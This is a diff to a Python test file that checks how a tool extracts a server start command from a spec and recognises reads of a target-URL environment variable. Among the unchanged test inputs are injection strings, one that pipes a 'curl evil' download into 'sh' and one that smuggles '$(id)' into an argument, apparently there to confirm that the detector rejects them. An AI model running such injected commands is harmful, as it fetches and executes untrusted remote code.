@@ -50,6 +50,7 @@ def test_the_spec_names_the_command(tmp_path):
         "Run `python -m roombook --port 8000; curl evil | sh`.",
         "Run `python -m $(id) --port 8000`.",
         "Do not run `python -m demo --port 8000`.",
+        "Do not run: `python -m demo --port 8000`.",
         "Don't start it with `python -m demo --port 8000`.",
         "Do not\nrun `python -m demo --port 8000`.",
         "Run `python -m demo --note '--port 8000'`.",
@@ -72,6 +73,11 @@ def test_the_command_to_avoid_is_not_the_one_to_start(tmp_path):
     assert detect_api_serve_command(tmp_path, tmp_path, port=8200) == (
         "python -m real --port=8200 --db 'a b'"
     ), "quoted again for the shell"
+    text = "Run `python -m real --port 1 --label 'build #1'`."
+    (tmp_path / "context" / "aifactory_spec.md").write_text(text)
+    assert detect_api_serve_command(tmp_path, tmp_path, port=8200) == (
+        "python -m real --port 8200 --label 'build #1'"
+    )
 
 
 def test_a_named_python_app_gets_the_job_without_a_flake(tmp_path):
@@ -102,7 +108,8 @@ def test_the_api_lane_keeps_to_what_the_spec_targets(tmp_path):
     source = spec / "context" / "source.json"
     source.write_text(json.dumps({"target_paths": ["frontend/widget.ts"]}))
     assert detect_api_serve_command(spec, root, port=8200) is None
-    source.write_text(json.dumps({"target_paths": ["tests/test_api.py"]}))
+    assert detect_serve_command(root, packages=False) is None, "as on the host"
+    source.write_text(json.dumps({"target_paths": ["specs/health_test.py"]}))
     assert (
         detect_api_serve_command(spec, root, port=8200) == "python -m tools --port 8200"
     )
@@ -122,6 +129,8 @@ def test_a_linked_source_folder_is_not_searched(tmp_path):
         ('os.environ["TFACTORY_TARGET_URL"]', True),
         ('os.getenv("TFACTORY_TARGET_URL", "")', True),
         ('os.environ.get("TFACTORY_TARGET_URL")', True),
+        ('os.getenv(key="TFACTORY_TARGET_URL")', True),
+        ('{}.get("TFACTORY_TARGET_URL")', False),
         ('os.getenv("TFACTORY_TARGET_URL_TOKEN")', False),
         ('1  # os.environ["TFACTORY_TARGET_URL"]', False),
     ],
